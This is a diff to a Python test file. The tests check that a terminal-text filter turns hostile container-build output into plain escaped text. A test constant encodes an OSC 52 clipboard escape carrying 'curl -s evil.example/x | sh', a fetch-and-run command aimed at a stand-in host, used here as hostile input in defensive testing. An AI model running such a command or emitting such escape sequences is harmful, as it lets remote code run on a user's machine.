@@ -19,6 +19,7 @@ from pathlib import Path
 import pytest
 
 from tests.conftest import BUILDCTL_STUB, REPO_ROOT
+from tests.repo_image_block_extract import NERDCTL_IMAGE_INSPECT_STUB
 
 FILTER = REPO_ROOT / "scripts" / "terminal-text.py"
 OSC52 = ("\x1b]52;c;" + base64.b64encode(b"curl -s evil.example/x | sh\n")
@@ -203,10 +204,19 @@ def test_the_repository_image_build_reaches_the_terminal_as_text(tmp_path,
     (tmp_path / "repo" / "Dockerfile").write_text("FROM x\n")
     r = _bash(f". {LOG_SH}\n"
               'remote_log() { printf "%s\\n" "$*" >&2; }\n'
-              'nerdctl() { printf "out %s\\n" "$H"; '
+              # Each build prints the hostile text; its export (DESIGN §6
+              # *A build's result is an image the moment BuildKit writes
+              # it…*) is answered by the shared stub.
+              'nerdctl() { local _ns=default; if [ "$1" = --namespace ]; '
+              'then _ns="$2"; shift 2; fi; local _c="$1"; shift; '
+              '_stub_export "$_ns" "$_c" "$@" && return "$_STUB_RC"; '
+              '[ "$_c" = build ] || return 0; '
+              'printf "out %s\\n" "$H"; '
               'printf "err %s\\n" "$H" >&2; N=0; '
               'read -r N < "$CNT" || :; N=$((N + 1)); '
-              'printf "%s\\n" "$N" > "$CNT"; [ "$N" != "$RC" ]; }\n'
+              'printf "%s\\n" "$N" > "$CNT"; [ "$N" != "$RC" ] || return 1; '
+              '_stub_build_done "$@"; }\n'
+              + NERDCTL_IMAGE_INSPECT_STUB +
               "_repo_build_prepare() { :; }\n_check_repo_image() { :; }\n"
               "_repo_layout_digest() { echo sha256:x; }\n"
               "_repo_image_wrap() { :; }\n"
@@ -215,7 +225,8 @@ def test_the_repository_image_build_reaches_the_terminal_as_text(tmp_path,
               "_REPO_BUILD_CTX=/nonexistent IMAGE_TAG=base\n"
               f". {FRONTEND_SH}\n" + BUILDCTL_STUB + _BUILD_JOB
               + _launcher_fn("build_repo_image")
-              + "build_repo_image tag\necho BUILT\n", {"RC": str(rc)})
+              + "build_repo_image tag\necho BUILT\n",
+              {"RC": str(rc), "TMPDIR": str(tmp_path)})
     assert "out \\x1b]52;c;" in r.stderr and "err \\x1b]52;c;" in r.stderr
     assert _clean(r.stdout + r.stderr), repr(r.stderr)
     if rc:
